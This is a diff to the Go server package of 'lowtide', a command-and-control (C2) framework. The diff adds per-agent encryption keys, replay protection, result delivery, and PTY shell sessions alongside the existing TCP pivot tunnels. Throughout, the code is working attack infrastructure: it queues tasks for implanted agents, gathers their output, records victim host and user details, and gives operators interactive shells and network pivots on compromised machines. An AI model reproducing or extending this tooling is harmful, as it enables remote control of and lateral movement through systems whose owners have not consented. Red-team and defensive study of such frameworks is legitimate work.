@@ -1,6 +1,8 @@
-// Package server implements the lowtide C2 server: an encrypted beacon
-// endpoint for agents, an encrypted operator API for the console, a task
-// queue with long-poll delivery, and TCP tunnel multiplexing for pivoting.
+// Package server implements the lowtide C2 server: a sealed beacon endpoint
+// for agents (per-agent derived keys), an immediate result intake endpoint,
+// an encrypted operator API, a task queue with long-poll delivery, an
+// in-memory result store with TTL, and frame multiplexing for TCP pivots and
+// PTY sessions.
 package server
 
 import (
@@ -14,6 +16,7 @@ import (
 	"log/slog"
 	"net/http"
 	"os"
+	"regexp"
 	"sort"
 	"strings"
 	"sync"
@@ -21,6 +24,14 @@ import (
 
 	"github.com/mrofcodyx/lowtide/internal/proto"
 )
+
+const (
+	resultTTL        = 5 * time.Minute
+	maxStoredResults = 256
+	replayTTL        = 15 * time.Minute
+)
+
+var agentIDRe = regexp.MustCompile(`^[A-Za-z0-9][A-Za-z0-9._-]{0,63}$`)
 
 type Config struct {
 	Listen    string
@@ -39,6 +50,12 @@ type Server struct {
 	agents map[string]*agentState
 	amux   sync.Mutex
 	audit  *os.File
+	replay *replayCache
+}
+
+type resultEntry struct {
+	res proto.Result
+	at  time.Time
 }
 
 type agentState struct {
@@ -48,13 +65,16 @@ type agentState struct {
 	last    time.Time
 	tasks   []proto.Task
 	notify  chan struct{}
-	results map[string]proto.Result
+	results map[string]resultEntry
 	waiters map[string]chan proto.Result
 	tunnels map[string]*tunnel
 }
 
 type frame struct {
 	data []byte
+	kind string
+	cols int
+	rows int
 	eof  bool
 	err  string
 }
@@ -74,12 +94,42 @@ func (t *tunnel) close() {
 	t.once.Do(func() { close(t.done) })
 }
 
+// replayCache remembers (id, nonce) pairs for replayTTL so a captured
+// envelope cannot be replayed inside the timestamp window.
+type replayCache struct {
+	mu        sync.Mutex
+	seen      map[string]time.Time
+	lastPrune time.Time
+}
+
+func (c *replayCache) fresh(key string, now time.Time) bool {
+	c.mu.Lock()
+	defer c.mu.Unlock()
+	if c.seen == nil {
+		c.seen = map[string]time.Time{}
+	}
+	if now.Sub(c.lastPrune) > time.Minute || len(c.seen) > 8192 {
+		for k, t := range c.seen {
+			if now.Sub(t) > replayTTL {
+				delete(c.seen, k)
+			}
+		}
+		c.lastPrune = now
+	}
+	if t, ok := c.seen[key]; ok && now.Sub(t) <= replayTTL {
+		return false
+	}
+	c.seen[key] = now
+	return true
+}
+
 func New(cfg Config) *Server {
 	s := &Server{
 		cfg:    cfg,
 		log:    slog.New(slog.NewTextHandler(os.Stderr, &slog.HandlerOptions{Level: slog.LevelInfo})),
 		mux:    http.NewServeMux(),
 		agents: map[string]*agentState{},
+		replay: &replayCache{},
 	}
 	if cfg.AuditPath != "" {
 		f, err := os.OpenFile(cfg.AuditPath, os.O_CREATE|os.O_WRONLY|os.O_APPEND, 0o600)
@@ -93,6 +143,7 @@ func New(cfg Config) *Server {
 		io.WriteString(w, "ok\n")
 	})
 	s.mux.HandleFunc("/v1/agent/beacon", s.handleBeacon)
+	s.mux.HandleFunc("/v1/agent/result", s.handleAgentResult)
 	s.mux.HandleFunc("/v1/agent/tunnel/up", s.handleAgentUp)
 	s.mux.HandleFunc("/v1/agent/tunnel/down", s.handleAgentDown)
 	s.mux.HandleFunc("/v1/op/agents", s.handleOpAgents)
@@ -147,22 +198,14 @@ func readAll(r *http.Request) ([]byte, error) {
 	return io.ReadAll(io.LimitReader(r.Body, 64<<20))
 }
 
-func (s *Server) writeSealed(w http.ResponseWriter, label string, v any) {
-	b, err := proto.Seal(s.cfg.Key, label, v)
+func (s *Server) writeOp(w http.ResponseWriter, r *http.Request, v any) {
+	b, err := proto.Seal(s.cfg.Key, "op", "", v)
 	if err != nil {
 		http.Error(w, "seal error", http.StatusInternalServerError)
 		return
 	}
 	w.Header().Set("Content-Type", "application/json")
 	w.Write(b)
-}
-
-func (s *Server) readSealed(r *http.Request, label string, out any) error {
-	body, err := readAll(r)
-	if err != nil {
-		return err
-	}
-	return proto.Open(s.cfg.Key, label, body, out)
 }
 
 func (s *Server) opAuthorized(r *http.Request) bool {
@@ -173,22 +216,86 @@ func (s *Server) opAuthorized(r *http.Request) bool {
 	return subtle.ConstantTimeCompare([]byte(got), []byte(s.cfg.OpToken)) == 1
 }
 
-func (s *Server) writeOp(w http.ResponseWriter, r *http.Request, v any) {
-	s.writeSealed(w, "op", v)
-}
-
+// readOp authenticates the bearer token (when configured), opens the sealed
+// operator envelope with the master key and enforces freshness and replay.
 func (s *Server) readOp(w http.ResponseWriter, r *http.Request, out any) bool {
 	if !s.opAuthorized(r) {
 		s.event("auth_fail", map[string]any{"endpoint": r.URL.Path, "why": "operator token"})
 		http.Error(w, "forbidden", http.StatusForbidden)
 		return false
 	}
-	if err := s.readSealed(r, "op", out); err != nil {
+	body, err := readAll(r)
+	if err != nil {
+		http.Error(w, "bad body", http.StatusBadRequest)
+		return false
+	}
+	env, err := proto.ParseEnvelope(body)
+	if err != nil || env.V != proto.Version || env.ID != "" {
+		s.event("auth_fail", map[string]any{"endpoint": r.URL.Path, "why": "bad envelope"})
+		http.Error(w, "forbidden", http.StatusForbidden)
+		return false
+	}
+	if err := proto.OpenEnv(s.cfg.Key, "op", env, out); err != nil {
 		s.event("auth_fail", map[string]any{"endpoint": r.URL.Path, "why": err.Error()})
 		http.Error(w, "forbidden", http.StatusForbidden)
 		return false
 	}
+	now := time.Now()
+	if !proto.Fresh(env.T, now) {
+		s.event("auth_fail", map[string]any{"endpoint": r.URL.Path, "why": "stale envelope"})
+		http.Error(w, "forbidden", http.StatusForbidden)
+		return false
+	}
+	if !s.replay.fresh("op|"+env.N, now) {
+		s.event("auth_fail", map[string]any{"endpoint": r.URL.Path, "why": "replay"})
+		http.Error(w, "forbidden", http.StatusForbidden)
+		return false
+	}
 	return true
+}
+
+// openAgent authenticates an agent request: derives the per-agent key from
+// the envelope's agent id, opens the envelope, then enforces freshness and
+// replay protection. Returns the authenticated agent id.
+func (s *Server) openAgent(w http.ResponseWriter, r *http.Request, out any) (string, bool) {
+	body, err := readAll(r)
+	if err != nil {
+		http.Error(w, "bad body", http.StatusBadRequest)
+		return "", false
+	}
+	env, err := proto.ParseEnvelope(body)
+	if err != nil || env.V != proto.Version || !agentIDRe.MatchString(env.ID) {
+		s.event("auth_fail", map[string]any{"endpoint": r.URL.Path, "why": "bad envelope"})
+		http.Error(w, "forbidden", http.StatusForbidden)
+		return "", false
+	}
+	if err := proto.OpenEnv(s.cfg.Key.AgentKey(env.ID), "a2s", env, out); err != nil {
+		s.event("auth_fail", map[string]any{"endpoint": r.URL.Path, "why": err.Error()})
+		http.Error(w, "forbidden", http.StatusForbidden)
+		return "", false
+	}
+	now := time.Now()
+	if !proto.Fresh(env.T, now) {
+		s.event("auth_fail", map[string]any{"endpoint": r.URL.Path, "why": "stale envelope"})
+		http.Error(w, "forbidden", http.StatusForbidden)
+		return "", false
+	}
+	if !s.replay.fresh(env.ID+"|"+env.N, now) {
+		s.event("auth_fail", map[string]any{"endpoint": r.URL.Path, "why": "replay"})
+		http.Error(w, "forbidden", http.StatusForbidden)
+		return "", false
+	}
+	return env.ID, true
+}
+
+func (s *Server) writeAgent(w http.ResponseWriter, id string, v any) {
+	b, err := proto.Seal(s.cfg.Key.AgentKey(id), "s2a", id, v)
+	if err != nil {
+		http.Error(w, "seal error", http.StatusInternalServerError)
+		return
+	}
+	w.Header().Set("Content-Type", "application/json")
+	w.Write(b)
 }
 
 func (s *Server) event(name string, fields map[string]any) {
@@ -219,7 +326,7 @@ func (s *Server) getOrCreateAgent(b proto.Beacon) *agentState {
 		ag = &agentState{
 			first:   now,
 			notify:  make(chan struct{}, 1),
-			results: map[string]proto.Result{},
+			results: map[string]resultEntry{},
 			waiters: map[string]chan proto.Result{},
 			tunnels: map[string]*tunnel{},
 		}
@@ -251,6 +358,50 @@ func (s *Server) pushTask(agentID string, t proto.Task) error {
 	return nil
 }
 
+// pruneResultsLocked drops expired results and caps the stored set. The
+// caller holds ag.mu.
+func pruneResultsLocked(ag *agentState, now time.Time) {
+	for id, e := range ag.results {
+		if now.Sub(e.at) > resultTTL {
+			delete(ag.results, id)
+		}
+	}
+	for len(ag.results) > maxStoredResults {
+		var oldest string
+		var ot time.Time
+		for id, e := range ag.results {
+			if oldest == "" || e.at.Before(ot) {
+				oldest, ot = id, e.at
+			}
+		}
+		delete(ag.results, oldest)
+	}
+}
+
+// deliverResult hands a result to the waiting operator or stores it until
+// resultTTL so a late poll can still collect it.
+func (s *Server) deliverResult(ag *agentState, agentID string, res proto.Result) {
+	ag.mu.Lock()
+	if ch, ok := ag.waiters[res.TaskID]; ok {
+		delete(ag.waiters, res.TaskID)
+		ag.mu.Unlock()
+		select {
+		case ch <- res:
+		default:
+		}
+	} else {
+		now := time.Now()
+		ag.results[res.TaskID] = resultEntry{res: res, at: now}
+		pruneResultsLocked(ag, now)
+		ag.mu.Unlock()
+	}
+	status := "ok"
+	if !res.OK {
+		status = "error"
+	}
+	s.event("result", map[string]any{"agent": agentID, "task": res.TaskID, "status": status})
+}
+
 // --- agent endpoints ---
 
 func (s *Server) handleBeacon(w http.ResponseWriter, r *http.Request) {
@@ -259,35 +410,22 @@ func (s *Server) handleBeacon(w http.ResponseWriter, r *http.Request) {
 		return
 	}
 	var req proto.BeaconReq
-	if err := s.readSealed(r, "a2s", &req); err != nil {
-		s.event("auth_fail", map[string]any{"endpoint": "beacon", "why": err.Error()})
-		http.Error(w, "forbidden", http.StatusForbidden)
+	id, ok := s.openAgent(w, r, &req)
+	if !ok {
 		return
 	}
 	if req.Beacon.AgentID == "" {
-		http.Error(w, "no agent id", http.StatusBadRequest)
+		req.Beacon.AgentID = id
+	}
+	if req.Beacon.AgentID != id {
+		http.Error(w, "agent id mismatch", http.StatusBadRequest)
 		return
 	}
 	ag := s.getOrCreateAgent(req.Beacon)
 	ag.mu.Lock()
 	ag.b = req.Beacon
 	ag.last = time.Now()
-	for _, res := range req.Results {
-		if ch, ok := ag.waiters[res.TaskID]; ok {
-			delete(ag.waiters, res.TaskID)
-			ch <- res
-		} else {
-			ag.results[res.TaskID] = res
-		}
-	}
 	ag.mu.Unlock()
-	for _, res := range req.Results {
-		status := "ok"
-		if !res.OK {
-			status = "error"
-		}
-		s.event("result", map[string]any{"agent": req.Beacon.AgentID, "task": res.TaskID, "status": status})
-	}
 
 	wait := parseWait(req.Wait, 20*time.Second)
 	timer := time.NewTimer(wait)
@@ -302,7 +440,7 @@ func (s *Server) handleBeacon(w http.ResponseWriter, r *http.Request) {
 			batch := append([]proto.Task(nil), ag.tasks[:n]...)
 			ag.tasks = ag.tasks[n:]
 			ag.mu.Unlock()
-			s.writeSealed(w, "s2a", proto.BeaconResp{Tasks: batch})
+			s.writeAgent(w, id, proto.BeaconResp{Tasks: batch})
 			return
 		}
 		ch := ag.notify
@@ -310,12 +448,33 @@ func (s *Server) handleBeacon(w http.ResponseWriter, r *http.Request) {
 		select {
 		case <-ch:
 		case <-timer.C:
-			s.writeSealed(w, "s2a", proto.BeaconResp{})
+			s.writeAgent(w, id, proto.BeaconResp{})
 			return
 		case <-r.Context().Done():
 			return
 		}
 	}
+}
+
+func (s *Server) handleAgentResult(w http.ResponseWriter, r *http.Request) {
+	var push proto.ResultPush
+	id, ok := s.openAgent(w, r, &push)
+	if !ok {
+		return
+	}
+	ag := s.findAgent(id)
+	if ag == nil {
+		ag = s.getOrCreateAgent(proto.Beacon{AgentID: id})
+	}
+	ack := make([]string, 0, len(push.Results))
+	for _, res := range push.Results {
+		if res.TaskID == "" {
+			continue
+		}
+		s.deliverResult(ag, id, res)
+		ack = append(ack, res.TaskID)
+	}
+	s.writeAgent(w, id, proto.ResultPushResp{Ack: ack})
 }
 
 func (s *Server) tunnelFor(agentID, tunnelID string) *tunnel {
@@ -342,61 +501,73 @@ func (s *Server) dropTunnel(agentID, tunnelID string) {
 	}
 }
 
-func (s *Server) handleAgentUp(w http.ResponseWriter, r *http.Request) {
-	var msg proto.TMsg
-	if err := s.readSealed(r, "a2s", &msg); err != nil {
-		http.Error(w, "forbidden", http.StatusForbidden)
-		return
-	}
-	t := s.tunnelFor(msg.AgentID, msg.TunnelID)
-	if t == nil {
-		s.writeSealed(w, "s2a", proto.Ack{OK: false, Error: "unknown tunnel"})
-		return
-	}
-	f := frame{err: msg.Err, eof: msg.EOF}
+func frameFromMsg(msg proto.TMsg) (frame, bool) {
+	f := frame{kind: msg.Kind, cols: msg.Cols, rows: msg.Rows, eof: msg.EOF, err: msg.Err}
 	if msg.Data != "" {
 		b, err := base64.StdEncoding.DecodeString(msg.Data)
 		if err != nil {
-			s.writeSealed(w, "s2a", proto.Ack{OK: false, Error: "bad base64"})
-			return
+			return frame{}, false
 		}
 		f.data = b
 	}
+	return f, true
+}
+
+func msgFromFrame(tunnelID string, f frame) proto.TMsg {
+	out := proto.TMsg{TunnelID: tunnelID, Kind: f.kind, Cols: f.cols, Rows: f.rows, EOF: f.eof, Err: f.err}
+	if len(f.data) > 0 {
+		out.Data = base64.StdEncoding.EncodeToString(f.data)
+	}
+	return out
+}
+
+func (s *Server) handleAgentUp(w http.ResponseWriter, r *http.Request) {
+	var msg proto.TMsg
+	id, ok := s.openAgent(w, r, &msg)
+	if !ok {
+		return
+	}
+	t := s.tunnelFor(id, msg.TunnelID)
+	if t == nil {
+		s.writeAgent(w, id, proto.Ack{OK: false, Error: "unknown tunnel"})
+		return
+	}
+	f, ok := frameFromMsg(msg)
+	if !ok {
+		s.writeAgent(w, id, proto.Ack{OK: false, Error: "bad base64"})
+		return
+	}
 	select {
 	case t.toOp <- f:
-		s.writeSealed(w, "s2a", proto.Ack{OK: true})
+		s.writeAgent(w, id, proto.Ack{OK: true})
 	case <-t.done:
-		s.writeSealed(w, "s2a", proto.Ack{OK: false, Error: "closed"})
+		s.writeAgent(w, id, proto.Ack{OK: false, Error: "closed"})
 	case <-time.After(30 * time.Second):
-		s.writeSealed(w, "s2a", proto.Ack{OK: false, Error: "tunnel busy"})
+		s.writeAgent(w, id, proto.Ack{OK: false, Error: "tunnel busy"})
 	case <-r.Context().Done():
 	}
 }
 
 func (s *Server) handleAgentDown(w http.ResponseWriter, r *http.Request) {
 	var msg proto.TMsg
-	if err := s.readSealed(r, "a2s", &msg); err != nil {
-		http.Error(w, "forbidden", http.StatusForbidden)
+	id, ok := s.openAgent(w, r, &msg)
+	if !ok {
 		return
 	}
-	t := s.tunnelFor(msg.AgentID, msg.TunnelID)
+	t := s.tunnelFor(id, msg.TunnelID)
 	if t == nil {
-		s.writeSealed(w, "s2a", proto.TMsg{TunnelID: msg.TunnelID, Err: "unknown tunnel"})
+		s.writeAgent(w, id, proto.TMsg{TunnelID: msg.TunnelID, Err: "unknown tunnel"})
 		return
 	}
 	timer := time.NewTimer(parseWait(msg.Wait, 20*time.Second))
 	defer timer.Stop()
 	select {
 	case f := <-t.toAgent:
-		out := proto.TMsg{TunnelID: msg.TunnelID, EOF: f.eof, Err: f.err}
-		if len(f.data) > 0 {
-			out.Data = base64.StdEncoding.EncodeToString(f.data)
-		}
-		s.writeSealed(w, "s2a", out)
+		s.writeAgent(w, id, msgFromFrame(msg.TunnelID, f))
 	case <-t.done:
-		s.writeSealed(w, "s2a", proto.TMsg{TunnelID: msg.TunnelID, Err: "closed"})
+		s.writeAgent(w, id, proto.TMsg{TunnelID: msg.TunnelID, Err: "closed"})
 	case <-timer.C:
-		s.writeSealed(w, "s2a", proto.TMsg{TunnelID: msg.TunnelID})
+		s.writeAgent(w, id, proto.TMsg{TunnelID: msg.TunnelID})
 	case <-r.Context().Done():
 	}
 }
@@ -413,11 +584,15 @@ func (s *Server) handleOpAgents(w http.ResponseWriter, r *http.Request) {
 	list := make([]proto.AgentSummary, 0, len(s.agents))
 	for id, ag := range s.agents {
 		ag.mu.Lock()
+		window := 45 * time.Second
+		if d, err := time.ParseDuration(ag.b.Sleep); err == nil && d+15*time.Second > window {
+			window = d + 15*time.Second
+		}
 		sum := proto.AgentSummary{
 			ID: id, Hostname: ag.b.Hostname, User: ag.b.User, UID: ag.b.UID,
 			OS: ag.b.OS, Arch: ag.b.Arch, Kernel: ag.b.Kernel, PID: ag.b.PID,
 			First: ag.first, Last: ag.last,
-			Online:  now.Sub(ag.last) < 60*time.Second,
+			Online:  now.Sub(ag.last) < window,
 			Tasks:   len(ag.tasks),
 			Tunnels: len(ag.tunnels),
 		}
@@ -455,10 +630,11 @@ func (s *Server) handleOpResult(w http.ResponseWriter, r *http.Request) {
 		return
 	}
 	ag.mu.Lock()
-	if res, ok := ag.results[req.TaskID]; ok {
+	pruneResultsLocked(ag, time.Now())
+	if e, ok := ag.results[req.TaskID]; ok {
 		delete(ag.results, req.TaskID)
 		ag.mu.Unlock()
-		s.writeOp(w, r, proto.OpResultResp{Found: true, Result: res})
+		s.writeOp(w, r, proto.OpResultResp{Found: true, Result: e.res})
 		return
 	}
 	ch := make(chan proto.Result, 1)
@@ -499,7 +675,7 @@ func (s *Server) handleOpTunnelOpen(w http.ResponseWriter, r *http.Request) {
 		s.writeOp(w, r, proto.OpTunnelOpenResp{Error: "unknown agent"})
 		return
 	}
-	if req.Host == "" || req.Port < 1 || req.Port > 65535 {
+	if req.Host == "" || (req.Host != "pty" && (req.Port < 1 || req.Port > 65535)) {
 		s.writeOp(w, r, proto.OpTunnelOpenResp{Error: "bad target"})
 		return
 	}
@@ -511,25 +687,30 @@ func (s *Server) handleOpTunnelOpen(w http.ResponseWriter, r *http.Request) {
 	ag.mu.Lock()
 	ag.tunnels[t.id] = t
 	ag.mu.Unlock()
-	task := proto.Task{ID: randID(), Type: "tunnel_open", Args: map[string]any{
-		"tunnel_id": t.id, "host": req.Host, "port": float64(req.Port),
-	}}
+	args := map[string]any{"tunnel_id": t.id, "host": req.Host, "port": float64(req.Port)}
+	for k, v := range req.Args {
+		args[k] = v
+	}
+	task := proto.Task{ID: randID(), Type: "tunnel_open", Args: args}
 	if err := s.pushTask(req.AgentID, task); err != nil {
 		s.dropTunnel(req.AgentID, t.id)
 		s.writeOp(w, r, proto.OpTunnelOpenResp{Error: err.Error()})
 		return
 	}
-	s.event("tunnel_open", map[string]any{"agent": req.AgentID, "tunnel": t.id, "target": fmt.Sprintf("%s:%d", req.Host, req.Port)})
+	target := fmt.Sprintf("%s:%d", req.Host, req.Port)
+	if req.Host == "pty" {
+		target = "pty"
+	}
+	s.event("tunnel_open", map[string]any{"agent": req.AgentID, "tunnel": t.id, "target": target})
 	s.writeOp(w, r, proto.OpTunnelOpenResp{TunnelID: t.id})
 }
 
-func (s *Server) opTunnel(r *http.Request, agentID string) *tunnel {
-	// operator endpoints address tunnels by id alone; find across agents
+func (s *Server) opTunnel(tunnelID string) *tunnel {
 	s.mu.Lock()
 	defer s.mu.Unlock()
 	for _, ag := range s.agents {
 		ag.mu.Lock()
-		t := ag.tunnels[agentID]
+		t := ag.tunnels[tunnelID]
 		ag.mu.Unlock()
 		if t != nil {
 			return t
@@ -543,19 +724,15 @@ func (s *Server) handleOpTunnelSend(w http.ResponseWriter, r *http.Request) {
 	if !s.readOp(w, r, &msg) {
 		return
 	}
-	t := s.opTunnel(r, msg.TunnelID)
+	t := s.opTunnel(msg.TunnelID)
 	if t == nil {
 		s.writeOp(w, r, proto.Ack{OK: false, Error: "unknown tunnel"})
 		return
 	}
-	f := frame{eof: msg.EOF, err: msg.Err}
-	if msg.Data != "" {
-		b, err := base64.StdEncoding.DecodeString(msg.Data)
-		if err != nil {
-			s.writeOp(w, r, proto.Ack{OK: false, Error: "bad base64"})
-			return
-		}
-		f.data = b
+	f, ok := frameFromMsg(msg)
+	if !ok {
+		s.writeOp(w, r, proto.Ack{OK: false, Error: "bad base64"})
+		return
 	}
 	select {
 	case t.toAgent <- f:
@@ -573,7 +750,7 @@ func (s *Server) handleOpTunnelRecv(w http.ResponseWriter, r *http.Request) {
 	if !s.readOp(w, r, &msg) {
 		return
 	}
-	t := s.opTunnel(r, msg.TunnelID)
+	t := s.opTunnel(msg.TunnelID)
 	if t == nil {
 		s.writeOp(w, r, proto.TMsg{TunnelID: msg.TunnelID, Err: "unknown tunnel"})
 		return
@@ -582,13 +759,8 @@ func (s *Server) handleOpTunnelRecv(w http.ResponseWriter, r *http.Request) {
 	defer timer.Stop()
 	select {
 	case f := <-t.toOp:
-		out := proto.TMsg{TunnelID: msg.TunnelID, EOF: f.eof, Err: f.err}
-		if len(f.data) > 0 {
-			out.Data = base64.StdEncoding.EncodeToString(f.data)
-		}
-		s.writeOp(w, r, out)
+		s.writeOp(w, r, msgFromFrame(msg.TunnelID, f))
 	case <-t.done:
-		s.dropTunnel(t.agentID, t.id)
 		s.writeOp(w, r, proto.TMsg{TunnelID: msg.TunnelID, Err: "closed"})
 	case <-timer.C:
 		s.writeOp(w, r, proto.TMsg{TunnelID: msg.TunnelID})
@@ -601,7 +773,7 @@ func (s *Server) handleOpTunnelClose(w http.ResponseWriter, r *http.Request) {
 	if !s.readOp(w, r, &req) {
 		return
 	}
-	t := s.opTunnel(r, req.TunnelID)
+	t := s.opTunnel(req.TunnelID)
 	if t == nil {
 		s.writeOp(w, r, proto.Ack{OK: true})
 		return
